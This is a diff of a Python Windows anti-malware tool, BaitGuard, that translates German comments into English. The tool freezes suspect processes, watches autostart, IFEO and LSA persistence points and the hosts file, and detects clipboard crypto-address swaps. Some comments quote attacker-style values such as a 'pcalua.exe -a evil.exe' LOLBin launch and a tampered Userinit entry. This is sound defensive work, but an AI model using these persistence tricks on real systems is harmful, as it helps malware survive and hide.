+    """Lift one block, or without exe all BaitGuard blocks."""
     if exe:
         subprocess.run([sysexe("netsh.exe"), "advfirewall", "firewall", "delete", "rule", f"name={FW_PREFIX}{exe}"],
                        capture_output=True, creationflags=subprocess.CREATE_NO_WINDOW)
@@ -2178,38 +2178,38 @@ def restart_explorer(pid):
     except psutil.Error as e:
         log(f"Explorer-Neustart fehlgeschlagen: {e}")
         return
-    time.sleep(4)  # Windows startet den Explorer normalerweise selbst neu
+    time.sleep(4)  # Windows normally restarts Explorer by itself
     if not any((p.info["name"] or "").lower() == "explorer.exe" for p in psutil.process_iter(["name"])):
-        # ohne Admin-Rechte starten, sonst liefe der Desktop mit Admin-Rechten
+        # start without admin rights, otherwise the desktop would run with admin rights
         subprocess.Popen([sysexe("runas.exe"), "/trustlevel:0x20000", os.path.join(os.environ["SystemRoot"], "explorer.exe")],
                          creationflags=subprocess.CREATE_NO_WINDOW)
 
 
 def _tree(pid):
-    """Prozess + alle Kindprozesse (Malware startet oft Helfer, die sonst weiterlaufen)."""
+    """Process + all child processes (malware often starts helpers that would otherwise keep running)."""
     import psutil
     p = psutil.Process(pid)
     return p, p.children(recursive=True)
 
 
 def windows_host(exe):
-    """Windows-eigener Dienst/Host (WmiPrvSE, svchost, taskhostw ...)? Nie als Starter einfrieren: eingefrorenes
-    WmiPrvSE legte ganz WMI lahm (Setup, Aufgabenplanung hingen). Skript-Hosts wie cmd/powershell bleiben einfrierbar."""
+    """Windows' own service/host (WmiPrvSE, svchost, taskhostw ...)? Never freeze as a launcher: a frozen
+    WmiPrvSE crippled all of WMI (setup, task scheduler hung). Script hosts like cmd/powershell stay freezable."""
     win = os.path.normcase(os.environ.get("SystemRoot", "C:\\Windows")) + os.sep
     return os.path.normcase(exe).startswith(win) and os.path.basename(exe).lower() not in SCRIPT_HOSTS
 
 
 def droppers(pid, own_pid, depth=8):
-    """Wer hat den Taeter gestartet? Nachlader/Dropper starten die Malware sonst einfach neu. Liefert die
-    Eltern-Prozesse [(pid, exe)], solange sie selbst einfrierbar sind (unsigniert/Skript). Explorer,
-    Systemprozesse und verifizierte Apps (Steam, Browser ...) beenden die Kette."""
+    """Who started the culprit? Otherwise loaders/droppers simply restart the malware. Returns the
+    parent processes [(pid, exe)] as long as they are freezable themselves (unsigned/script). Explorer,
+    system processes and verified apps (Steam, browsers ...) end the chain."""
     import psutil
     out = []
     try:
         p = psutil.Process(pid)
         for _ in range(depth):
             par = p.parent()
-            if par is None or par.create_time() > p.create_time():  # PID neu vergeben: nicht der echte Elternteil
+            if par is None or par.create_time() > p.create_time():  # PID reused: not the real parent
                 break
             exe = par.exe()
             if windows_host(exe) or classify(exe, par.pid, own_pid) != "freeze":
@@ -2226,18 +2226,18 @@ def freeze(pid):
     try:
         p, kids = _tree(pid)
         if FROZEN.get(pid) == p.create_time():
-            return "EINGEFROREN"  # schon angehalten: doppeltes Anhalten wuerde "Fortsetzen" blockieren
+            return "EINGEFROREN"  # already suspended: suspending twice would block "Resume"
         for c in kids:
             try:
                 c.suspend()
             except psutil.Error:
                 pass
-        p.suspend()  # Fehler hier = nicht eingefroren, nicht verschweigen
+        p.suspend()  # error here = not frozen, do not hide it
         FROZEN[pid] = p.create_time()
         FROZEN_THREADS[pid] = {t.id for t in p.threads()}
         return "EINGEFROREN"
     except psutil.NoSuchProcess:
-        return "Programm war schon beendet"  # kurzer Zugriff, Programm weg, bevor wir es anhalten konnten
+        return "Programm war schon beendet"  # short access, program gone before we could suspend it
     except psutil.Error as e:
         return f"Einfrieren fehlgeschlagen: {e}"
 
@@ -2246,11 +2246,11 @@ def resume_tree(pid):
     import psutil
     for d in DROPPERS.pop(pid, []):
         resume_tree(d)
-    FROZEN.pop(pid, None)  # zuerst austragen, sonst haelt der Waechter das Auftauen fuer einen Angriff
+    FROZEN.pop(pid, None)  # remove first, otherwise the watchdog takes the thaw for an attack
     try:
         p, kids = _tree(pid)
     except psutil.NoSuchProcess:
-        return  # schon beendet: nichts aufzutauen, Internet-Sperre ist trotzdem aufgehoben
+        return  # already killed: nothing to thaw, the internet block is lifted anyway
     for c in [p] + kids:
         try:
             c.resume()
@@ -2266,7 +2266,7 @@ def kill_tree(pid):
     try:
         p, kids = _tree(pid)
     except psutil.NoSuchProcess:
-        return  # schon beendet
+        return  # already killed
     for c in kids + [p]:
         try:
             c.kill()
@@ -2275,9 +2275,9 @@ def kill_tree(pid):
 
 
 def frozen_watch(watcher):
-    """Jede Sekunde: taut ein anderer Prozess (z. B. ein Helfer der Malware) einen eingefrorenen
-    Prozess wieder auf, wird er sofort beendet. Neue Threads (z. B. von aussen eingeschleust) werden
-    hier angehalten; 4x pro Sekunde, damit sie hoechstens kurz laufen. Kosten nur, solange etwas eingefroren ist."""
+    """Every second: if another process (e.g. a malware helper) thaws a frozen
+    process, it is killed immediately. New threads (e.g. injected from outside) are
+    suspended here; 4x per second so they run only briefly. Costs only while something is frozen."""
     import psutil
     while not STOPPING.is_set():
         time.sleep(0.25)
@@ -2297,8 +2297,8 @@ def frozen_watch(watcher):
 
 
 def thawed(p, original):
-    """Wurde ein beim Einfrieren vorhandener Thread fortgesetzt? Neue Threads legt Windows selbst an
-    (Thread-Pool, ~30 s nach dem Einfrieren) - die werden still mit angehalten, das ist kein Angriff."""
+    """Was a thread that existed at freeze time resumed? Windows creates new threads itself
+    (thread pool, ~30 s after freezing) - those are silently suspended too, that is not an attack."""
     k32 = ctypes.windll.kernel32
     resumed = False
     for t in p.threads():
@@ -2308,17 +2308,17 @@ def thawed(p, original):
         try:
             prev = k32.SuspendThread(h)
             if prev == 0 and t.id in original:
-                resumed = True  # lief wieder: jemand hat aufgetaut
+                resumed = True  # was running again: someone thawed it
             elif prev not in (0, 0xFFFFFFFF):
-                k32.ResumeThread(h)  # war schon angehalten: Zaehler zurueck
-            # prev == 0 bei neuem Thread: bleibt angehalten (Zaehler 1 wie alle anderen)
+                k32.ResumeThread(h)  # was already suspended: reset the counter
+            # prev == 0 for a new thread: stays suspended (counter 1 like all others)
         finally:
             k32.CloseHandle(h)
     return resumed
 
 
-# ---------------------------------------------------------------- Autostart-Waechter
-# Fast jede Schadsoftware traegt sich irgendwo ein, um nach dem Neustart wieder zu laufen.
+# ---------------------------------------------------------------- autostart watchdog
+# Almost every malware registers itself somewhere to run again after a reboot.
 
 RUN_KEYS = ("Software\\Microsoft\\Windows\\CurrentVersion\\Run",
             "Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce",
@@ -2327,26 +2327,26 @@ RUN_KEYS = ("Software\\Microsoft\\Windows\\CurrentVersion\\Run",
             "Software\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\RunOnce")
 TASKS_DIR = os.path.join(os.environ.get("SystemRoot", "C:\\Windows"), "System32", "Tasks")
 HOSTS = os.path.join(os.environ.get("SystemRoot", "C:\\Windows"), "System32", "drivers", "etc", "hosts")
-_TASK_CACHE = {}  # Pfad -> (mtime, Befehl)
-# Orte, die Windows selbst mit katalog-signierten System32-Dateien belegt (sonst Fehlalarm nach jedem Update)
+_TASK_CACHE = {}  # path -> (mtime, command)
+# Places Windows itself fills with catalog-signed System32 files (otherwise false alarm after every update)
 SYSTEM_SLOTS = ("\\Winlogon\\", "\\Control\\Lsa\\", "\\Windows\\AppInit_DLLs")
 
 
 def system_slot(key, val):
-    """Reicht hier eine Datei in System32? Nur HKLM (HKCU-Winlogon schreibt jeder) und ohne Argumente
-    (sonst startet ein LOLBin wie "pcalua.exe -a boese.exe" Fremdcode)."""
+    """Is a file in System32 enough here? Only HKLM (HKCU Winlogon is writable by anyone) and without arguments
+    (otherwise a LOLBin like "pcalua.exe -a evil.exe" starts foreign code)."""
     return (key.startswith("HKLM\\") and any(s in key for s in SYSTEM_SLOTS)
             and command_target(val) == (val or "").strip().strip('"'))
 
 
 def command_target(cmd):
-    """Startbefehl -> Pfad der gestarteten Datei (zum Scannen)."""
+    """Start command -> path of the started file (for scanning)."""
     cmd = os.path.expandvars(cmd or "").strip()
     if cmd.lower().startswith("\\??\\"):
         cmd = cmd[4:]
     if cmd.lower().startswith("\\systemroot\\"):
         cmd = os.path.join(os.environ.get("SystemRoot", "C:\\Windows"), cmd[12:])
-    if os.path.isfile(cmd):  # Treiber ohne Endung, Pfad mit Leerzeichen (z. B. CPUID-SDK von NZXT CAM)
+    if os.path.isfile(cmd):  # driver without extension, path with spaces (e.g. CPUID SDK of NZXT CAM)
         return cmd
     m = (re.match(r'"([^"]+)"', cmd)
          or re.match(r"(.+?\.(?:exe|dll|sys|bat|cmd|ps1|vbs|js|jse|wsf|hta|scr|com|lnk))\b", cmd, re.I))
@@ -2354,22 +2354,22 @@ def command_target(cmd):
 
 
 def trusted_target(path, system_ok=False):
-    """Autostart-Ziel gueltig signiert und kein Skript-Programm? (Treiber stehen oft ohne Ordner drin.)
-    system_ok: Datei in System32 & Co. reicht (Winlogon/LSA-Dateien sind katalog-signiert, is_signed sagt nein)."""
+    """Autostart target validly signed and not a script program? (Drivers are often listed without a folder.)
+    system_ok: a file in System32 & co. is enough (Winlogon/LSA files are catalog-signed, is_signed says no)."""
     if not path or os.path.basename(path).lower() in SCRIPT_HOSTS:
         return False
     return any(is_signed(c) or system_ok and os.path.isfile(c) and in_system_dir(c) for c in target_candidates(path))
 
 
 def target_candidates(path):
-    """Absolute Kandidaten fuer ein Autostart-Ziel (Treiber/LSA-Pakete stehen oft ohne Ordner drin)."""
+    """Absolute candidates for an autostart target (drivers/LSA packages are often listed without a folder)."""
     sr = os.environ.get("SystemRoot", "C:\\Windows")
     return [c for c in (path, os.path.join(sr, path), os.path.join(sr, "System32", path),
                         os.path.join(sr, "System32", "drivers", path)) if os.path.isabs(c)]
 
 
 def new_entries(base, cur):
-    """Eintraege, die neu sind oder deren Befehl sich geaendert hat."""
+    """Entries that are new or whose command has changed."""
     return {k: v for k, v in cur.items() if base.get(k) != v}
 
 
@@ -2388,7 +2388,7 @@ def _task_command(path):
 
 
 def autostart_snapshot():
-    """Alle Orte, von denen Programme automatisch starten: Name -> Befehl."""
+    """All places from which programs start automatically: name -> command."""
     import winreg
     snap = {}
 
@@ -2407,7 +2407,7 @@ def autostart_snapshot():
                 i += 1
                 if only is not None and name not in only:
                     continue
-                if split:  # jedes Ziel einzeln, sonst versteckt sich "userinit.exe,C:\\boese.exe" hinter dem ersten
+                if split:  # each target separately, otherwise "userinit.exe,C:\\evil.exe" hides behind the first one
                     for t in slot_entries(val):
                         snap[f"{hname}\\{sub}\\{name}\\{t}"] = t
                 elif val not in ("", None):
@@ -2432,16 +2432,16 @@ def autostart_snapshot():
             values(hive, hname, sub)
     for hive, hname in ((winreg.HKEY_CURRENT_USER, "HKCU"), (winreg.HKEY_LOCAL_MACHINE, "HKLM")):
         values(hive, hname, "Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon", {"Shell", "Userinit"}, True)
-    values(winreg.HKEY_LOCAL_MACHINE, "HKLM", "SYSTEM\\CurrentControlSet\\Control\\Lsa",  # laedt DLLs in lsass
+    values(winreg.HKEY_LOCAL_MACHINE, "HKLM", "SYSTEM\\CurrentControlSet\\Control\\Lsa",  # loads DLLs into lsass
            {"Notification Packages", "Security Packages", "Authentication Packages"}, True)
     values(winreg.HKEY_LOCAL_MACHINE, "HKLM", "Software\\Microsoft\\Windows NT\\CurrentVersion\\Windows",
            {"AppInit_DLLs"})
     for ifeo in ("Software\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options",
                  "Software\\WOW6432Node\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options"):
-        for name in subkeys(ifeo):  # "Debugger" kapert den Start eines Programms
+        for name in subkeys(ifeo):  # "Debugger" hijacks the start of a program
             values(winreg.HKEY_LOCAL_MACHINE, "HKLM", f"{ifeo}\\{name}", {"Debugger"})
     spe = "Software\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit"
-    for name in subkeys(spe):  # startet ein Programm, sobald ein anderes endet
+    for name in subkeys(spe):  # starts a program as soon as another one exits
         values(winreg.HKEY_LOCAL_MACHINE, "HKLM", f"{spe}\\{name}", {"MonitorProcess"})
     svc = "SYSTEM\\CurrentControlSet\\Services"
     for name in subkeys(svc):
@@ -2459,7 +2459,7 @@ def autostart_snapshot():
                 snap[f"Aufgabe {path[len(TASKS_DIR):]}"] = _task_command(path)
             except OSError:
                 pass
-    try:  # hosts-Datei: leitet z. B. bank.de auf eine gefaelschte Seite um
+    try:  # hosts file: redirects e.g. bank.de to a fake site
         with open(HOSTS, encoding="utf-8", errors="ignore") as f:
             for line in f:
                 line = " ".join(line.split("#")[0].split())
@@ -2474,18 +2474,18 @@ def autostart_snapshot():
 def _safe_thread(fn):
     try:
         fn()
-    except Exception as e:  # Zusatz-Waechter: Fehler nur protokollieren, die 30-s-Pruefung laeuft weiter
+    except Exception as e:  # extra watchdog: only log errors, the 30 s check keeps running
         log(f"{fn.__name__} fehlgeschlagen: {e!r}")
 
 
-AUTOSTART_POKE = threading.Event()  # Windows meldet eine Aenderung: sofort pruefen statt erst nach 30 s
+AUTOSTART_POKE = threading.Event()  # Windows reports a change: check right away instead of after 30 s
 
 
 def autostart_notify():
-    """Laesst sich von Windows wecken, sobald ein Run-Key oder Autostart-Ordner geaendert wird. Sonst koennte
-    Malware den Eintrag erst beim Herunterfahren setzen und gleich nach dem Start loeschen (zwischen zwei Pruefungen)."""
+    """Lets Windows wake it as soon as a Run key or startup folder changes. Otherwise
+    malware could set the entry only at shutdown and delete it right after startup (between two checks)."""
     import win32api, win32con, win32event, win32file
-    arm = []  # (Handle, Funktion zum erneuten Scharfschalten)
+    arm = []  # (handle, function to re-arm)
     for hive in (win32con.HKEY_CURRENT_USER, win32con.HKEY_LOCAL_MACHINE):
         for sub in RUN_KEYS:
             try:
@@ -2511,7 +2511,7 @@ def autostart_notify():
 
 
 def autostart_loop(watcher):
-    """Alle 30 s: neue Autostart-Eintraege melden und das gestartete Programm von Defender pruefen."""
+    """Every 30 s: report new autostart entries and let Defender scan the started program."""
     base_file = os.path.join(APP_DIR, "autostart.json")
     try:
         with open(base_file, encoding="utf-8") as f:
@@ -2525,13 +2525,13 @@ def autostart_loop(watcher):
         try:
             cur = autostart_snapshot()
             if base is None:
-                base = cur  # erster Lauf: Ist-Zustand merken, nichts melden
+                base = cur  # first run: remember the current state, report nothing
             else:
                 new = new_entries(base, cur)
                 if new:
                     base.update(new)
                     log("Neue Autostart-Eintraege: " + " | ".join(f"{k} = {v}" for k, v in new.items()))
-                    # Spiele/Treiber/Updater mit gueltiger Signatur: nur Protokoll. Alarm nur fuer Unsigniertes.
+                    # Games/drivers/updaters with a valid signature: log only. Alarm only for unsigned ones.
                     bad = {k: v for k, v in new.items()
                            if not trusted_target(command_target(v), system_slot(k, v))}
                     if bad:
@@ -2548,13 +2548,13 @@ def autostart_loop(watcher):
                 json.dump(base, f)
         except Exception as e:
             log(f"Autostart-Pruefung fehlgeschlagen: {e!r}")
-        if AUTOSTART_POKE.wait(30):  # geweckt: kurz warten, bis z. B. ein Installer fertig geschrieben hat
+        if AUTOSTART_POKE.wait(30):  # woken: wait briefly until e.g. an installer has finished writing
             STOPPING.wait(1)
         AUTOSTART_POKE.clear()
 
 
-# ---------------------------------------------------------------- Zwischenablage-Waechter
-# "Clipper": Malware ersetzt eine kopierte Krypto-Adresse/IBAN blitzschnell durch die des Diebs.
+# ---------------------------------------------------------------- clipboard watchdog
+# "Clipper": malware swaps a copied crypto address/IBAN in a flash for the thief's one.
 
 ADDRESS_PATTERNS = (
     ("Bitcoin", r"bc1[02-9ac-hj-np-z]{11,71}|[13][a-km-zA-HJ-NP-Z1-9]{25,34}"),
@@ -2578,9 +2578,9 @@ def address_kind(text):
 
 
 def clipper_swap(old, new, seconds, user_input=True):
-    """Wurde eine Adresse durch eine andere derselben Art ersetzt - sofort (1,5 s) oder ohne dass der Benutzer
-    dazwischen Tastatur/Maus benutzt hat (bis 60 s)? Ohne Eingabe kann nur ein Programm kopiert haben;
-    ein Dieb, der einfach 2 s wartet, wuerde sonst nicht auffallen."""
+    """Was an address replaced by another of the same kind - immediately (1.5 s) or without the user
+    using keyboard/mouse in between (up to 60 s)? Without input only a program can have copied;
+    a thief who simply waits 2 s would otherwise go unnoticed."""
     kind = address_kind(old)
     if (kind and (seconds <= 1.5 or not user_input and seconds <= 60) and address_kind(new) == kind
             and old.strip() != new.strip()):
@@ -2619,7 +2619,7 @@ def clipboard_guard(watcher):
         nonlocal seq, last, last_t
         s = user32.GetClipboardSequenceNumber()
         if s == seq:
-            return  # z. B. unser eigenes Leeren
+            return  # e.g. our own clearing
         seq = s
         if not SETTINGS["guard_clipboard"]:
             return
@@ -2634,7 +2634,7 @@ def clipboard_guard(watcher):
                 exe = psutil.Process(pid).exe() if pid else ""
             except psutil.Error:
                 exe = ""
-            # leeren statt zurueckschreiben: so wird nie eine falsche Adresse eingefuegt
+            # clear instead of writing back: this way a wrong address is never pasted
             try:
                 win32clipboard.OpenClipboard()
                 win32clipboard.EmptyClipboard()
@@ -2653,14 +2653,14 @@ def clipboard_guard(watcher):
             return
         last, last_t = text, now
 
-    try:  # Windows meldet jede Aenderung selbst: kein Abfragen 100x pro Sekunde, der Thread schlaeft sonst ganz
+    try:  # Windows reports every change itself: no polling 100x per second, the thread sleeps otherwise
         import win32api, win32con, win32gui
 
         def wndproc(hwnd, msg, wp, lp):
             if msg == 0x031D:  # WM_CLIPBOARDUPDATE
                 try:
                     on_change()
-                except Exception as e:  # ein Fehler darf den Waechter nicht beenden
+                except Exception as e:  # an error must not end the watchdog
                     log(f"Zwischenablage-Pruefung fehlgeschlagen: {e!r}")
                 return 0
             return win32gui.DefWindowProc(hwnd, msg, wp, lp)
@@ -2683,8 +2683,8 @@ def clipboard_guard(watcher):
 
 
 def guard_loop(watcher):
-    """Alle 15 s: Koeder, deren Ueberwachung, Windows-Einstellung, Ereignisprotokoll-Dienst und
-    Autostart pruefen und reparieren."""
+    """Every 15 s: check and repair baits, their auditing, the Windows setting, the event log service and
+    autostart."""
     import psutil
     while not STOPPING.is_set():
         time.sleep(CHECK_SECONDS)
@@ -2712,7 +2712,7 @@ def guard_pass(watcher, psutil):
     watcher.update(state)
     if psutil.win_service_get("EventLog").status() != "running":
         problems.append(("Windows-Ereignisprotokoll-Dienst", "laeuft nicht - BaitGuard ist blind", True))
-    if watcher.broken:  # Abo vom Ereignisprotokoll abgerissen: neu abonnieren, Luecke nachmelden
+    if watcher.broken:  # subscription to the event log broke: subscribe again, replay the gap
         watcher.broken = False
         since = datetime.datetime.now(datetime.timezone.utc) - datetime.timedelta(seconds=CHECK_SECONDS * 2)
         watcher.start()
@@ -2723,7 +2723,7 @@ def guard_pass(watcher, psutil):
         problems.append(("BaitGuard-Autostart", "war geloescht - wieder eingerichtet", True))
     for name in check_foreign_edits((SETTINGS_FILE, ALLOWED)):
         problems.append((name, "wurde von aussen geaendert - zurueckgesetzt", True))
-    if watcher.sysmon_sub:  # Admin-Malware stoppt/entfernt gern Sysmon: dann waere die Prozess-Ueberwachung blind
+    if watcher.sysmon_sub:  # admin malware likes to stop/remove Sysmon: then process monitoring would be blind
         alive = sysmon_running(psutil)
         if not alive and watcher.sysmon_alive:
             problems.append(("Sysmon", "laeuft nicht mehr - Prozess-Ueberwachung ist blind (Angriff?)", True))
@@ -2731,7 +2731,7 @@ def guard_pass(watcher, psutil):
     for problem in problems:
         watcher.report(*problem)
     for extra in (audit_real_stores, lambda w: idle_full_scan(w, psutil)):
-        try:  # Zusatzpruefungen duerfen die Selbstpruefung nicht abbrechen
+        try:  # extra checks must not abort the self-check
             extra(watcher)
         except Exception as e:
             log(f"Zusatzpruefung fehlgeschlagen: {e!r}")
@@ -2750,15 +2750,15 @@ def idle_seconds():
 
 
 def fullscreen_app():
-    """Vollbild-Spiel/Praesentation im Vordergrund? Unklar -> ja (lieber nicht scannen)."""
+    """Fullscreen game/presentation in the foreground? Unclear -> yes (better not scan)."""
     state = ctypes.c_int(0)
     if ctypes.windll.shell32.SHQueryUserNotificationState(ctypes.byref(state)) != 0:
         return True
-    return state.value in (2, 3, 4)  # BUSY, D3D-Vollbild, Praesentation
+    return state.value in (2, 3, 4)  # BUSY, D3D fullscreen, presentation
 
 
 def foreground_busy(psutil):
-    """Rechnet das Fenster im Vordergrund (Spiel mit Controller, Video)? GetLastInputInfo sieht keine Gamepads."""
+    """Is the foreground window computing (game with controller, video)? GetLastInputInfo does not see gamepads."""
     pid = ctypes.c_ulong(0)
     ctypes.windll.user32.GetWindowThreadProcessId(ctypes.windll.user32.GetForegroundWindow(), ctypes.byref(pid))
     try:
@@ -2776,7 +2776,7 @@ def last_full_scan():
 
 
 def idle_full_scan(watcher, psutil):
-    """Einmal im Monat ein Defender-Vollscan - nur wenn niemand am PC sitzt (Spiele sollen nicht ruckeln)."""
+    """A Defender full scan once a month - only when nobody sits at the PC (games should not stutter)."""
     if not SETTINGS["full_scan"]:
         return
     batt = psutil.sensors_battery()
@@ -2789,7 +2789,7 @@ def idle_full_scan(watcher, psutil):
         try:
             FULL_SCAN["last"] = last_full_scan()
         except (OSError, ValueError, subprocess.SubprocessError) as e:
-            FULL_SCAN["last"] = now  # unbekannt: lieber nicht scannen, in einer Stunde neu fragen
+            FULL_SCAN["last"] = now  # unknown: better not scan, ask again in an hour
             log(f"Defender-Status nicht lesbar: {e!r}")
     if full_scan_due(FULL_SCAN["last"], now, SETTINGS["full_scan_days"]):
         FULL_SCAN["running"] = True
@@ -2803,7 +2803,7 @@ def run_full_scan(watcher):
         p = subprocess.Popen([MPCMDRUN, "-Scan", "-ScanType", "2"], stdout=subprocess.DEVNULL,
                              stderr=subprocess.DEVNULL, creationflags=subprocess.CREATE_NO_WINDOW)
         while p.poll() is None and not STOPPING.wait(5):
-            if idle_seconds() < 60 or fullscreen_app() or foreground_busy(psutil):  # Benutzer ist zurueck: PC nicht ausbremsen
+            if idle_seconds() < 60 or fullscreen_app() or foreground_busy(psutil):  # user is back: do not slow down the PC
                 subprocess.run([MPCMDRUN, "-Scan", "-Cancel"], capture_output=True,
                                creationflags=subprocess.CREATE_NO_WINDOW)
                 log("Defender-Vollscan abgebrochen - PC wird wieder benutzt, naechster Versuch im Leerlauf")
@@ -2813,32 +2813,32 @@ def run_full_scan(watcher):
                                                 "Windows-Sicherheit > Schutzverlauf")
         else:
             log(f"Defender-Vollscan beendet (Code {p.returncode})")
-        FULL_SCAN["last"] = datetime.datetime.now(datetime.timezone.utc)  # auch bei Fehler: erst in 30 Tagen wieder
+        FULL_SCAN["last"] = datetime.datetime.now(datetime.timezone.utc)  # also on error: next time only in 30 days
     finally:
         FULL_SCAN["running"] = False
 
 
-# ---------------------------------------------------------------- Oberflaeche
+# ---------------------------------------------------------------- user interface
 
 BG, CARD, FG, MUTED, RED, GREEN = "#0f1115", "#1a1d24", "#e8eaf0", "#8a90a0", "#ff4d5e", "#3ddc84"
 
 
 def other_instance_running():
-    """Laeuft wirklich ein anderes BaitGuard? (Den Mutex koennte auch Malware angelegt haben.)"""
+    """Is another BaitGuard really running? (Malware could also have created the mutex.)"""
     import psutil
     me = os.getpid()
-    exes = {os.path.normcase(sys.executable), os.path.normcase(OWN_EXE)}  # auch: Kopie aus dist_new gestartet
+    exes = {os.path.normcase(sys.executable), os.path.normcase(OWN_EXE)}  # also: copy started from dist_new
     for p in psutil.process_iter(["exe", "pid", "create_time"]):
         if p.info["pid"] != me and p.info["exe"] and os.path.normcase(p.info["exe"]) in exes:
             if not getattr(sys, "frozen", False):
-                try:  # Entwicklungsmodus: nur python-Prozesse mit diesem Skript zaehlen
+                try:  # development mode: count only python processes with this script
                     if not any(a.endswith("baitguard.py") for a in p.cmdline()):
                         continue
                 except psutil.Error:
                     continue
-            # Angehaltenes/haengendes BaitGuard (z. B. per Admin suspendiert): tickt nicht mehr -> ersetzen.
-            # Nur im fertigen Build und erst, wenn der andere Prozess laenger als HEARTBEAT_STALE laeuft
-            # (sonst wuerde die Minuten-Aufgabe eine gerade startende Instanz abschiessen = Flattern).
+            # Suspended/hung BaitGuard (e.g. suspended by admin): no longer ticks -> replace it.
+            # Only in the finished build and only once the other process has run longer than HEARTBEAT_STALE
+            # (otherwise the per-minute task would kill an instance that is just starting = flapping).
             if (getattr(sys, "frozen", False) and not heartbeat_fresh()
                     and time.time() - (p.info["create_time"] or 0) > HEARTBEAT_STALE):
                 try:
@@ -2852,7 +2852,7 @@ def other_instance_running():
 
 
 def msgbox(text, flags=0x10):
-    """Windows-Meldung (immer im Vordergrund). 0x10 = Fehler, 0x40 = Info."""
+    """Windows message box (always on top). 0x10 = error, 0x40 = info."""
     return ctypes.windll.user32.MessageBoxW(None, text, "BaitGuard", flags | 0x40000)
 
 
@@ -2860,12 +2860,12 @@ WIN_LANG = {0x07: "de", 0x09: "en", 0x0A: "es", 0x0C: "fr", 0x10: "it", 0x13: "n
 
 
 def ui_lang():
-    """Sprache von Windows, wenn BaitGuard sie kann, sonst Englisch."""
+    """Windows language if BaitGuard supports it, else English."""
     return WIN_LANG.get(ctypes.windll.kernel32.GetUserDefaultUILanguage() & 0x3FF, "en")
 
 
 def cur_lang():
-    """Gewaehlte Sprache, bei "auto" die von Windows."""
+    """Chosen language, for "auto" the one of Windows."""
     return SETTINGS["language"] if SETTINGS["language"] != "auto" else ui_lang()
 
 
@@ -2873,7 +2873,7 @@ WEEKLY_HITS = ("EINGEFROREN", "BEENDET", "MANIPULATION", "nur gewarnt", "nachgem
 
 
 def weekly_summary(lines, now):
-    """(harmlose Zugriffe, Treffer) der letzten 7 Tage aus den events.log-Zeilen."""
+    """(harmless accesses, hits) of the last 7 days from the events.log lines."""
     since = now - datetime.timedelta(days=7)
     infos = hits = 0
     for line in lines:
@@ -2892,7 +2892,7 @@ def weekly_summary(lines, now):
 
 
 def weekly_due(now):
-    """Ist ein Wochenbericht faellig? Erster Aufruf: nur Startzeit merken (erster Bericht in 7 Tagen)."""
+    """Is a weekly report due? First call: only remember the start time (first report in 7 days)."""
     try:
         with open(WEEKLY) as f:
             last = datetime.datetime.fromisoformat(f.read().strip())
@@ -2905,18 +2905,18 @@ def weekly_due(now):
     return last is not None
 
 
-# ---------------------------------------------------------------- Fenster ohne Windows-Titelleiste
-_KEEP = []  # Rueckruf-Funktionen duerfen nie vom Speicher-Aufraeumer geloescht werden (sonst Absturz)
+# ---------------------------------------------------------------- window without Windows title bar
+_KEEP = []  # callback functions must never be freed by the garbage collector (otherwise crash)
 def _cloak(win, on):
-    """DWM-Tarnung: Fenster existiert und WebView2 zeichnet, aber man sieht es nicht (kein schwarzes Aufblitzen)."""
+    """DWM cloaking: the window exists and WebView2 draws, but it is not visible (no black flash)."""
     h = ctypes.c_void_p(win.native.Handle.ToInt64())
     dwm = ctypes.windll.dwmapi
-    dwm.DwmSetWindowAttribute(h, 3, ctypes.byref(ctypes.c_int(1)), 4)  # ohne Ein-/Ausblend-Animation
+    dwm.DwmSetWindowAttribute(h, 3, ctypes.byref(ctypes.c_int(1)), 4)  # without fade-in/out animation
     dwm.DwmSetWindowAttribute(h, 13, ctypes.byref(ctypes.c_int(1 if on else 0)), 4)  # DWMWA_CLOAK
 
 
 def taskbar_button(win, on):
-    """Taskleisten-Knopf eines sichtbaren (nur getarnten) Fensters entfernen/zurueckholen: Tarnung allein laesst ihn stehen."""
+    """Remove/restore the taskbar button of a visible (only cloaked) window: cloaking alone leaves it there."""
     ole = ctypes.windll.ole32
     ole.CoInitialize(None)
     clsid, iid, obj = (ctypes.c_byte * 16)(), (ctypes.c_byte * 16)(), ctypes.c_void_p()
@@ -2934,8 +2934,8 @@ def taskbar_button(win, on):
 
 
 def park(win, on):
-    """Dashboard verstecken/zeigen per DWM-Tarnung statt hide(): WebView2 behaelt sein fertig gemaltes Bild und ist
-    beim Oeffnen sofort da (nach hide() war es ~1 s schwarz). Die Seite pausiert dabei selbst (window.__bgPause)."""
+    """Hide/show the dashboard via DWM cloaking instead of hide(): WebView2 keeps its finished image and is
+    there right away when opened (after hide() it was black for ~1 s). The page pauses itself meanwhile (window.__bgPause)."""
     _cloak(win, on)
     try:
         taskbar_button(win, not on)
@@ -2944,7 +2944,7 @@ def park(win, on):
 
 
 def pass_focus(win):
-    """Getarntes Fenster darf den Tastatur-Fokus nicht behalten: an das naechste sichtbare Fenster abgeben."""
+    """A cloaked window must not keep keyboard focus: hand it to the next visible window."""
     u = ctypes.WinDLL("user32")
     u.GetForegroundWindow.restype = u.GetWindow.restype = ctypes.c_void_p
     u.GetWindow.argtypes = [ctypes.c_void_p, ctypes.c_uint]
@@ -2961,16 +2961,16 @@ def pass_focus(win):
         cloaked = ctypes.c_int(0)
         ctypes.windll.dwmapi.DwmGetWindowAttribute(ctypes.c_void_p(h), 14, ctypes.byref(cloaked), 4)  # DWMWA_CLOAKED
         if (u.IsWindowVisible(h) and not u.IsIconic(h) and not cloaked.value and u.GetWindowTextLengthW(h)
-                and not u.GetWindow(h, 4)):  # GW_OWNER: keine Unterfenster/Tooltips
+                and not u.GetWindow(h, 4)):  # GW_OWNER: no child windows/tooltips
             u.SetForegroundWindow(h)
             break
 
 
 def show_cloaked(win, fallback):
-    """Fenster (mit hidden=True erzeugt) getarnt oeffnen; bring_in zeigt es, sobald der Inhalt gezeichnet ist.
-    Versteckt zeichnet WebView2 nichts, ungetarnt waere es ~1 s schwarz. fallback: spaetestens dann zeigen."""
+    """Open a window (created with hidden=True) cloaked; bring_in shows it as soon as the content is drawn.
+    Hidden, WebView2 draws nothing; uncloaked it would be black for ~1 s. fallback: show at the latest then."""
     def run():
-        for _ in range(6000):  # kalter Start der .exe (Laden von .NET) kann viele Sekunden dauern
